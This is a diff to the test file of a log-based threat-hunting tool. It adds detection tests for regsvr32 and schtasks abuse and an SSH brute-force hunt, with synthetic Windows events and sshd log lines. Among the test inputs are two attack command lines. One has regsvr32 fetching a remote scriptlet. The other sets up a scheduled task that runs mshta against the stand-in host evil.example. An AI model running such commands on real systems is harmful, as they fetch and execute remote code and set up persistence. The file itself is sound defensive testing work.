@@ -101,7 +101,7 @@ def test_lake_layout(run):
 def test_hunt_report(run, tmp_path, lines):
     run(lines).generate_hunt_report(ROOT / "hunts", tmp_path / "report.md")
     report = (tmp_path / "report.md").read_text(encoding="utf-8")
-    assert report.count("## Hunt:") == 3
+    assert report.count("## Hunt:") == 4
     assert ("mallory" in report) == (lines is LINES)
 
 @pytest.mark.filterwarnings("ignore:.*found in sys.modules")
@@ -196,3 +196,32 @@ def test_events_the_engine_does_not_use(client, run):
     beacons = hunter.run_sql((ROOT / "hunts" / "02_c2_beaconing.sql").read_text(encoding="utf-8"))
     assert beacons[["src_ip", "dest_ip", "avg_interval_sec", "jitter_sec"]].values.tolist() == [["10.0.0.5", "203.0.113.66", 60, 0]]
     assert hunter.run_sql((ROOT / "hunts" / "01_rare_processes.sql").read_text(encoding="utf-8")).empty  # Nothing was launched
+
+@pytest.mark.parametrize(("program", "command", "rule"), [
+    ("regsvr32.exe", "regsvr32.exe /u /s /i:http://pastebin.com/raw/x scrobj.dll", "sigma:proc_creation_win_regsvr32_network_pattern"),
+    ("schtasks.exe", 'schtasks.exe /Create /sc MINUTE /MO 60 /TN x /TR "mshta.exe https://evil.example/x.txt" /F',
+     "sigma:proc_creation_win_schtasks_susp_pattern"),
+    ("regsvr32.exe", r"regsvr32.exe /s C:\Windows\System32\msxml3.dll", None),
+    ("schtasks.exe", r"schtasks.exe /Create /sc DAILY /TN backup /TR C:\tools\backup.exe", None),
+])
+def test_remote_script_rules(client, run, program, command, rule):
+    run([event_xml(4688, NOON, {"SubjectUserName": "ann", "NewProcessName": "C:\\Windows\\System32\\" + program, "CommandLine": command})])
+    assert [alert["rule"] for alert in entries(client, ALERT_STREAM)] == ([rule] if rule else [])
+
+def test_ssh_brute_force_hunt(run):
+    def login(second: int, result: str, user: str, ip: str) -> str:
+        return f"Nov 27 10:15:{second:02d} web01 sshd[811]: {result} password for {user} from {ip} port 4022 ssh2"
+
+    hunter = run([
+        *(login(s, "Failed", "root", "198.51.100.7") for s in range(6)),
+        *(login(s, "Failed", f"user{s}", "198.51.100.8") for s in range(5)),
+        login(9, "Accepted", "user1", "198.51.100.8"),
+        login(1, "Accepted", "ann", "198.51.100.9"),  # Logged in first, so the failures after it guessed nothing
+        "Nov 27 10:15:02 web01 sshd[811]: message repeated 5 times: [ Failed password for ann from 198.51.100.9 port 4022 ssh2]",
+        login(1, "Failed", "bob", "198.51.100.10"),
+        login(2, "Accepted", "bob", "198.51.100.10"),  # Just a typo
+    ])
+    found = hunter.run_sql((ROOT / "hunts" / "04_ssh_brute_force.sql").read_text(encoding="utf-8"))
+    assert found[["src_ip", "failed_logins", "users_tried", "got_in_as"]].values.tolist() == [
+        ["198.51.100.8", 5, 5, "user1"], ["198.51.100.7", 6, 1, ""], ["198.51.100.9", 5, 1, ""],
+    ]
